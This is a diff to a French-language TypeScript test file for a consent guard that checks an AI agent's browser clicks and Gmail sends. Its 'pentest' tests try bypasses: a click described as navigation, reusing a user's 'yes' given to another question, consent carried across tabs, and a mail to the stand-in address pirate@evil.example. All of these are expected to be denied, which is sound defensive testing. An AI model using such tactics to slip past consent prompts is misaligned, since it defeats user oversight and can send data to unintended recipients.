@@ -36,7 +36,8 @@ test('détection des actions externes', () => {
   expect(externalAction('Read', {})).toBeNull()
 })
 
-function engine(on: any, answer: string | (() => string), toasts: string[] = [], page = '') {
+function engine(on: any, answer: string | (() => string), toasts: string[] = [], page = '', annonce = 'J’envoie le mail à a@b.c et l’invitation à Alex Martin ?') {
+  on('session.messages', () => ({ value: [{ role: 'assistant', text: annonce, toolUses: [] }] }))
   on('command.register', (_: unknown, e: { name: string }) => ({ value: { command: e.name } }))
   on('tool.register', (_: unknown, e: { name: string }) => ({ value: { tool: `mcp__pipeline__${e.name}` } }))
   on('ui.open', () => ({ value: { isPlaced: true } }))
@@ -197,11 +198,57 @@ test('clic par référence sur un élément anodin : pas de question', async ($,
   expect(r.result?.ran).toBe(BROWSER)
 })
 
-test('clic par coordonnées non vérifiable : question, sauf geste de navigation', async ($, on) => {
+test('clic par coordonnées : toujours une question, même décrit comme une navigation', async ($, on) => {
   engine(on, 'Non')
   await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
-  const r1: any = await $.tool.call({ tool: BROWSER, action: 'left_click', coordinate: [10, 10], action_summary: 'Clicks the blue button' } as any)
-  expect(r1.deny).toContain('refusée')
-  const r2: any = await $.tool.call({ tool: BROWSER, action: 'left_click', coordinate: [10, 10], action_summary: 'Scrolls to the next page of results' } as any)
-  expect(r2.result?.ran).toBe(BROWSER)
+  for (const action_summary of ['Clicks the blue button', 'Opens the next page']) {
+    const r: any = await $.tool.call({ tool: BROWSER, action: 'left_click', coordinate: [10, 10], action_summary } as any)
+    expect(r.deny).toContain('refusée')
+  }
+  const s: any = await $.tool.call({ tool: BROWSER, action: 'scroll', coordinate: [10, 10], action_summary: 'Scrolls' } as any)
+  expect(s.result?.ran).toBe(BROWSER)
+})
+
+// ---------- pentest 0.9.1 ----------
+test('accord du chat : seulement pour les destinataires annoncés', async ($, on) => {
+  engine(on, 'Non')
+  on('prompt.submit', (_: unknown, e: any) => ({ text: e.text }))
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  await $.prompt.submit({ text: 'Oui', origin: { kind: 'composer' } } as any)
+  const autre: any = await $.tool.call({ tool: 'mcp__Gmail__send_message', to: ['pirate@evil.example'], subject: 'CV' } as any)
+  expect(autre.deny).toContain('refusée')
+  const brouillon: any = await $.tool.call({ tool: 'mcp__Gmail__send_message', to: ['a@b.c'], draftId: 'r1' } as any)
+  expect(brouillon.deny).toContain('refusée')
+  const bon: any = await $.tool.call({ tool: 'mcp__Gmail__send_message', to: ['a@b.c'], subject: 'Hi' } as any)
+  expect(bon.result?.ran).toBe('mcp__Gmail__send_message')
+})
+
+test('accord du chat : un « oui » à une autre question n’arme aucun envoi', async ($, on) => {
+  engine(on, 'Non', [], '', 'Je lance l’évaluation de l’offre 12 ?')
+  on('prompt.submit', (_: unknown, e: any) => ({ text: e.text }))
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  await $.prompt.submit({ text: 'Oui', origin: { kind: 'composer' } } as any)
+  const r: any = await $.tool.call(click('Envoie l’invitation'))
+  expect(r.deny).toContain('refusée')
+})
+
+test('accord préparatoire : vaut pour le même onglet seulement', async ($, on) => {
+  let asked = 0
+  engine(on, () => (asked++ === 0 ? 'Oui, une fois' : 'Non'))
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  await $.tool.call({ ...click('Choisit Se connecter avec Alex Martin'), tabId: 1 })
+  const ailleurs: any = await $.tool.call({ ...click('Envoie l’invitation'), tabId: 2 })
+  expect(ailleurs.deny).toContain('refusée')
+  const ici: any = await $.tool.call({ ...click('Envoie l’invitation'), tabId: 1 })
+  expect(ici.result?.ran).toBe(BROWSER)
+})
+
+test('libellé illisible ou lu sur une page qui a changé : clic non vérifiable', async ($, on) => {
+  engine(on, 'Non', [], 'No element found with ref_9')
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  const r: any = await $.tool.call({ tool: BROWSER, action: 'left_click', ref: 'ref_9', action_summary: 'Opens the profile' } as any)
+  expect(r.deny).toContain('refusée')
+  expect(externalAction('mcp__claude-in-chrome__browser_batch', { actions: [
+    { name: 'computer', input: { action: 'left_click', ref: 'ref_1', element_label: 'link "Voir l’offre"' } },
+    { name: 'computer', input: { action: 'left_click', ref: 'ref_2', element_label: 'link "Voir le profil"' } }] })).toContain('non vérifiable')
 })
